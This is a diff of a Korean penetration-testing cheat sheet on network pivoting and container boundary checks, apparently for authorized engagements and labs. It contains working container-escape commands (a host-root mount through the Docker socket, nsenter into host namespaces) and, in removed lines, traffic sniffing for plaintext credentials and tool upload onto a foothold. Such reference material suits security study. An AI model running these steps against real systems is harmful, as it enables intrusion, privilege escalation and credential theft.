-`proxychains`는 프로그램의 소켓 호출을 가로채서 강제로 blocking 모드로 바꾸는데, nmap의 스캔 엔진은 애초에 여러 연결을 non-blocking으로 동시에 쏘고 select()/poll()로 관리하도록 설계되어 있다. 이 둘이 근본적으로 안 맞아서, -n, --max-parallelism 1, timeout 조정 등 뭘 해도 대부분 포트가 filtered로 잘못 나온다. nmap 자체 내장 --proxies socks4://... 옵션도 동일한 문제를 겪는다. SYN 스캔(-sS)은 애초에 raw socket이 필요해서 어떤 프록시로도 안 됨 — -sT(connect scan)만 가능하다.
+컨테이너로 보인다면 실제 도달 가능한 대역(`ip route`), 실행 권한, 마운트, 네트워크 네임스페이스를 함께 확인한다. 다른 호스트로 닿는 경로가 있는지가 피벗 가치의 핵심이다.
+
+### 컨테이너 경계 확인 메모
 
 ```bash
-# 이렇게 하면 대부분 filtered로 오판됨 (신뢰 불가)
-proxychains nmap -sT -Pn -n 172.16.5.35
+# 권한과 마운트된 런타임 소켓 확인
+capsh --print 2>/dev/null
+cat /proc/self/status | grep '^Cap'
+find / -maxdepth 3 \( -name docker.sock -o -name containerd.sock -o -name crio.sock \) 2>/dev/null
+ls -l /var/run/docker.sock 2>/dev/null
+
+# PID 1이 누구인지, 호스트 PID 공간이 공유되는지 확인
+ps -p 1 -o pid,comm,args
+readlink /proc/1/ns/pid
 ```
 
-대안 1 — sshuttle (proxychains 접두어 없이 일반 도구를 그대로 씀)
+위험한 capability나 소켓의 **존재만으로** 호스트 권한을 얻는 것은 아니다. 소켓을 실제로 사용할 권한과 런타임 설정을 확인해야 한다. Docker 데몬 소켓에 충분한 접근 권한이 있다면 호스트 파일시스템 마운트를 통한 권한 획득 가능성이 크다. `nsenter -t 1 ...`도 PID 1이 컨테이너의 프로세스라면 컨테이너 네임스페이스로 다시 들어갈 뿐이다. 호스트 네임스페이스가 실제로 노출돼 있는지 먼저 확인한다.
 
 ```bash
-sudo sshuttle -r user@<발판IP> --ssh-cmd "ssh -i <키파일>" <내부대역>/24 -x <발판IP>   # ← 수정
-# -x <발판IP> : 발판 자신의 IP는 라우팅에서 제외 (자기 자신 스캔 시 이상 동작 방지)
+# Docker 소켓에 접근 가능하고, 범위에 포함될 때 확인
+docker -H unix:///var/run/docker.sock info
 
-# 이후 proxychains 없이 그냥 사용
-nmap -sT -Pn -n <내부IP>
-curl http://<내부IP>/
+# 쓰기 권한이 있는 rootful Docker 데몬에서 호스트 루트 마운트 가능 여부 확인
+docker -H unix:///var/run/docker.sock run --rm -it -v /:/mnt ubuntu chroot /mnt /bin/sh
+
+# 호스트 PID 네임스페이스와 필요한 권한이 실제로 노출된 경우에만 의미 있음
+nsenter -t 1 -m -u -n -i -p /bin/sh
+
+# 도구 후보: 컨테이너 설정·소켓·capability 점검
+# https://github.com/stealthcopter/deepce
+# https://github.com/cdk-team/CDK
 ```
 
-주의: sshuttle도 완벽하지 않다. iptables REDIRECT 규칙으로 모든 아웃바운드 TCP를 로컬 리스너가 먼저 받아버리기 때문에, 대상이 실제로 응답 안 해도 모든 포트가 open으로 잘못 나올 수 있다. 스캔 결과가 의심스러우면 발판 머신에서 직접 nmap을 돌려서 교차검증할 것.
+---
 
-대안 2 — 발판 머신에서 직접 nmap 실행 (제일 확실함)
+## 관련 작업
 
-proxychains/sshuttle 둘 다 우회 계층을 거치는 한 근본적으로 완벽할 수 없다. 발판 머신 자체에 static nmap을 올려서 그 머신이 직접 내부망을 스캔하게 하는 게 가장 정확하다 (아래 "발판 머신에 도구 올리기" 참고). 다만 root shell이 이미 있어야 하고, 파일 업로드 흔적이 남는다는 트레이드오프가 있다.
-
-결론: SYN 스캔이나 완전한 정확도가 필요하면 ligolo-ng가 유일한 선택지다 (tun 인터페이스로 진짜 IP 패킷을 라우팅하기 때문에 SOCKS 계층 자체가 없음, 위 섹션 참고).
+- Metasploit 세션에서 내부 라우트와 SOCKS를 만들 때: [Metasploit — autoroute + socks_proxy](https://github.com/jaejun835/Cheat_Sheet/blob/main/common/tools/metasploit.md#L147)
+- RDP 연결에서 파일을 주고받을 때: [Linux → Windows — RDP 드라이브 리다이렉션](https://github.com/jaejun835/Cheat_Sheet/blob/main/common/file-transfer/linux-to-windows.md#L108)
+- 발판에 파일을 보낼 때: [파일 전송 목차](https://github.com/jaejun835/Cheat_Sheet/tree/main/common/file-transfer)
 
 ---
 
 ## 흐름
 
+```text
+발판의 인터페이스·라우트·실습 범위 확인
+  → 내 컴퓨터에서 시작하는 연결인지, 내부 호스트가 시작하는 연결인지 구분
+  → 발판 SSH가 되면 -L / -D / -J / sshuttle 중 목적에 맞게 선택
+  → SSH가 안 되면 양쪽 실행 파일과 연결 경로를 확인해 Chisel / Ligolo-ng 검토
+  → 작은 접속 테스트로 터널 확인
+  → 스캔 결과가 이상하면 발판의 직접 연결 결과와 교차 확인
 ```
-내부 서브넷 발견 (ip a / arp -a)
-  → SSH 가능하면 ProxyJump 또는 Dynamic 포워딩
-  → SSH 불가 / 방화벽 있으면 Chisel (HTTP 우회)
-  → 실전 편의성 최우선이면 Ligolo-ng (proxychains 불필요)
-  → proxychains 설정 후 내부망 nmap / nxc / impacket 사용
-```
-
----
-
-## 발판 머신에 도구 올리기 (static binary)
-
-발판 머신에 nmap 등이 없거나 구버전이면 정적 컴파일된(static) 바이너리를 올려서 사용해야 한다. 칼리의 /usr/bin/nmap을 그대로 올리면 대부분 실패한다 — 최신 라이브러리([libssl.so](http://libssl.so).3 등)에 의존하는 dynamic binary라서, 오래된 대상 OS에는 그 버전의 라이브러리가 없기 때문이다.
-
-```bash
-# 1단계 — 올리려는 바이너리가 dynamic인지 static인지 확인
-file /usr/bin/nmap        # 대부분 쉘 스크립트 래퍼, 진짜 바이너리는 아래
-file /usr/lib/nmap/nmap
-ldd /usr/lib/nmap/nmap    # 라이브러리 목록이 쭉 뜨면 dynamic → 그대로 올리면 위험
-
-# 2단계 — static binary 저장소에서 받기
-git clone --depth 1 https://github.com/andrew-d/static-binaries.git
-file static-binaries/binaries/linux/x86_64/nmap
-# "statically linked"면 성공, 바로 사용 가능
-
-# 3단계 — 로컬에서 실행 확인 후 SCP로 발판에 업로드
-./static-binaries/binaries/linux/x86_64/nmap --version
-scp -i <키파일> static-binaries/binaries/linux/x86_64/nmap user@<발판IP>:/tmp/nmap   # ← 수정
-
-# 발판에서
-chmod +x /tmp/nmap
-/tmp/nmap --version
-```
-
-### GitHub 다운로드가 막힐 때 (429 Too Many Requests)
-
-2025년부터 GitHub가 [raw.githubusercontent.com](http://raw.githubusercontent.com)에 대해 미인증 요청 전용 rate limit을 별도로 걸어서, wget/curl로 개별 파일(raw, blob URL)을 받으면 429 에러나 HTML 에러 페이지가 대신 저장되는 경우가 흔하다.
-
-```bash
-# 실패 패턴 — 429 또는 HTML이 저장됨
-curl -L https://raw.githubusercontent.com/user/repo/master/file -o file
-file file   # "HTML document" 면 실패한 것
-
-# 해결 1 — git clone은 다른 엔드포인트(smart HTTP)를 써서 이 제한을 덜 탐
-git clone --depth 1 https://github.com/user/repo.git
-
-# 해결 2 — jsDelivr CDN 미러 경유
-curl -L https://cdn.jsdelivr.net/gh/user/repo@master/path/to/file -o file
-```
-
----
-
-## 피벗 지점에서 패시브 스니핑 (tcpdump)
-
-루트 권한으로 내부망에 발을 걸친 호스트를 확보하면, 그 인터페이스를 지나가는 트래픽을 도청해서 평문 크리덴셜을 건질 수 있다. 능동적으로 뭔가 조작하는 게 아니라 그냥 지나가는 걸 듣기만 하는 패시브 스니핑이다 (ARP spoofing처럼 트래픽을 나한테 끌어오는 액티브 스니핑과 구분됨 — 액티브는 탐지 위험이 더 큼).
-
-```bash
-# 내부망 인터페이스에서 캡처 (시간 제한 걸어서 무한정 안 돌게)
-timeout 60 tcpdump -i <내부인터페이스> -s 65535 -w /tmp/capture.pcap
-
-# 로컬로 다운로드 후 분석
-scp -i <키파일> user@<발판IP>:/tmp/capture.pcap .   # ← 수정
-tcpdump -r capture.pcap -nn      # 빠르게 텍스트로 훑어보기
-wireshark capture.pcap           # GUI로 상세 분석
-```
-
-언제 유용한가: 사람이 실제로 로그인/파일공유 접속하는 사용자 VLAN에 위치한 경우 — 평문 프로토콜(FTP, HTTP Basic Auth, SMB NTLM 등) 크리덴셜을 잡을 가능성이 있다.
-
-언제 무의미한가: 지금처럼 사람이 없는 서버-서버 구간(DMZ, 백엔드 전용망)에 있으면, IGMP/ICMP6 multicast query, ARP request 같은 순수 프로토콜 관리 트래픽만 잡히고 끝나는 경우가 대부분이다. 이것도 "빈손"이라는 것 자체를 확인하는 것이 정찰의 일부다.
-
----
-
-## RCE 확보 직후: 이 발판이 진짜 호스트인지 컨테이너인지 판별하기
-
-초기 발판(웹쉘, RCE)을 얻으면 바로 피벗을 시도하기 전에, 이 호스트가 컨테이너인지 실제 호스트인지부터 확인해야 한다. 컨테이너면 대부분 격리돼 있어 피벗 가치가 낮고, 실제 호스트(특히 Docker를 직접 운영하는 호스트)면 다른 여러 서비스로 가는 관문일 수 있다.
-
-### 1순위 판별법 — 네트워크 인터페이스 이름으로 확정 (IP 대역 추측보다 신뢰도 높음)
-
-```bash
-ifconfig
-ip a
-```
-
-```
-docker0        # 있으면 이 서버는 Docker를 직접 실행하는 호스트다. 컨테이너 안에서는 이 인터페이스가 절대 안 보임
-br-*           # Docker가 커스텀 네트워크를 만들 때 생기는 브릿지, 이것도 호스트에만 있음
-veth*          # 호스트와 각 컨테이너를 1:1로 잇는 가상 케이블, 여러 개 있으면 이 호스트가 여러 컨테이너를 담고 있다는 뜻
-```
-
-이 세 종류 중 하나라도 있으면 확정적으로 호스트다. 컨테이너 안에서 `ifconfig`를 치면 보통 `eth0` 하나만 단순하게 보인다.
-
-### 2순위 판별법 — 컨테이너 안에서 직접 확인 (역방향 검증)
-
-```bash
-cat /proc/1/cgroup
-# 경로가 /docker/... 로 시작하면 현재 프로세스가 Docker cgroup 안에서 돌고 있다는 확정적 증거
-
-ls -la /.dockerenv
-# Docker가 컨테이너 시작 시 자동으로 만드는 마커 파일, 있으면 100% 컨테이너
-```
-
-이 두 파일은 호스트에서는 존재 자체가 없거나 다른 내용이 나온다. 다만 슬래시(`/`)가 필터링되는 Command Injection 환경에서는 이 경로 자체에 접근이 안 될 수 있다 — 이럴 때는 1순위 방법(인터페이스 이름)이 더 실용적이다.
-
-### 3순위 참고 — IP 대역 (보조 지표일 뿐, 단독 근거로 쓰지 말 것)
-
-| IP 대역 | 의미 | 주의 |
-| --- | --- | --- |
-| 172.17.0.0/16 | Docker 기본 브릿지 네트워크 | 컨테이너일 가능성 있음, 확정 아님 |
-| 172.18.0.0/16 ~ 172.31.0.0/16 | Docker 커스텀 브릿지 네트워크 | 컨테이너일 가능성 있음, 확정 아님 |
-| 192.168.122.0/24 | libvirt/KVM 기본 가상화 대역 | 가상화 관리망일 가능성 |
-
-실제 회사 내부망도 172.x 대역을 그대로 쓸 수 있다. IP 대역만 보고 "이건 Docker다"라고 단정하면 틀릴 수 있으니, 반드시 1순위(인터페이스 이름) 또는 2순위(cgroup/.dockerenv)로 확정하고, 그래도 애매하면 스코프 문서에 명시된 내부망 대역과 대조한다.
-
-### 판단 이후 액션
-
-- `docker0`/`br-*` 인터페이스가 있는 호스트로 확인되면: 이 호스트가 다른 여러 컨테이너(다른 vhost들)를 동시에 운영하고 있을 가능성이 높다 — 피벗/횡이동 가치가 높은 지점
-- 인터페이스가 실제 내부망(스코프 대역)에도 연결돼 있으면: 피벗팅 도구(ligolo-ng, chisel 등) 설정해서 내부망 스캔으로 이어감
-- 격리된 컨테이너로 확정되면: 이 발판은 "RCE 확보"라는 finding으로만 기록하고, 컨테이너 탈출 가능성만 가볍게 확인 후 다음 타겟으로 넘어감
-- 애매하면 `ip route`, `arp -a`로 그 호스트가 다른 어떤 대역과도 통신하는지 추가 확인
-
----
-
-## 컨테이너로 확정된 후: 탈출(escape) 시도
-
-`docker0`/`br-*`/`veth*`가 없어서 "컨테이너 확정"으로 끝내지 말고, 시간이 있으면 탈출 가능성도 확인한다. 컨테이너는 네임스페이스/cgroup으로 격리돼 있지만 커널은 호스트와 공유하기 때문에 설정 실수가 있으면 바로 호스트로 나갈 수 있다.
-
-### 1단계: 권한(capability) 확인
-
-```bash
-capsh --print | grep cap_sys_admin
-cat /proc/self/status | grep Cap
-```
-
-`CAP_SYS_ADMIN`, `CAP_SYS_PTRACE`, `CAP_SYS_MODULE` 같은 위험한 capability가 남아있으면 탈출 가능성이 높다.
-
-### 2단계: Docker 소켓이 마운트돼 있는지 확인 (제일 흔하고 확실한 탈출 경로)
-
-```bash
-find / -maxdepth 3 \( -name docker.sock -o -name containerd.sock -o -name crio.sock \) 2>/dev/null
-ls -la /var/run/docker.sock
-```
-
-소켓이 있으면, 그 소켓으로 새 컨테이너를 만들면서 호스트 루트 전체를 마운트해 즉시 호스트 셸을 얻을 수 있다.
-
-```bash
-docker -H unix:///var/run/docker.sock run --rm -it -v /:/mnt ubuntu chroot /mnt bash
-```
-
-### 3단계: 특권(privileged) 컨테이너인지 확인 + nsenter로 호스트 네임스페이스 진입
-
-```bash
-nsenter -t 1 -m -u -n -i -p sh 2>/dev/null || echo "host namespace entry blocked"
-# 호스트 PID 네임스페이스가 공유돼 있으면 더 간단히
-ps -ef | head -n 50
-nsenter -t 1 -m -u -n -i -p /bin/bash
-```
-
-### 4단계: 자동화 도구
-
-```bash
-# deepce — 마운트된 소켓, 취약한 CVE, capability 기반 우회를 자동 탐지/시도
-# https://github.com/stealthcopter/deepce
-
-# CDK — 컨테이너 침투 종합 툴킷 (엔진 취약점, 네트워크 스캔, 권한상승 자동화)
-# https://github.com/cdk-team/CDK
-```
-
-### 종합 확인 스크립트
-
-```bash
-ls -la /.dockerenv
-cat /proc/1/cgroup | grep docker
-ps aux | grep -E "(docker|containerd|runc)"
-env | grep -i container
-mount | grep -E "(proc|sys|dev)"
-df -h
-```
-
----
-
-## RDP 드라이브 리다이렉션 — 파일 전송 우회 (WinRM이 거부될 때)
-
-WinRM/evil-winrm이 권한 문제로 거부될 때(RDP만 허용된 계정인 경우), RDP 자체의 드라이브 공유 기능으로 파일을 주고받을 수 있다.
-
-```bash
-# +clipboard: 클립보드 공유 / /drive:<이름>,<로컬경로>: 드라이브 리다이렉션
-xfreerdp /v:<IP> /u:<user> /p:'<pass>' /cert:ignore +clipboard /drive:kali,/home/<user>  # ← 수정
-```
-
-```powershell
-# 윈도우 RDP 세션 안에서 리다이렉된 드라이브 확인
-net use
-# \\tsclient\<이름> 가 보이면 성공
-
-# 칼리 → 윈도우로 파일 가져오기
-copy \\tsclient\kali\tool.exe C:\Windows\Temp\tool.exe
-```
-
-칼리 윈도우가 아니라 **RDP 세션 안의 윈도우 터미널**에서 명령을 치고 있는지 프롬프트로 항상 확인할 것 (`PS C:\...>` vs `┌──(...)-[~]`) — 두 터미널이 거의 비슷해 보여서 액션을 연결하기 쉽다.
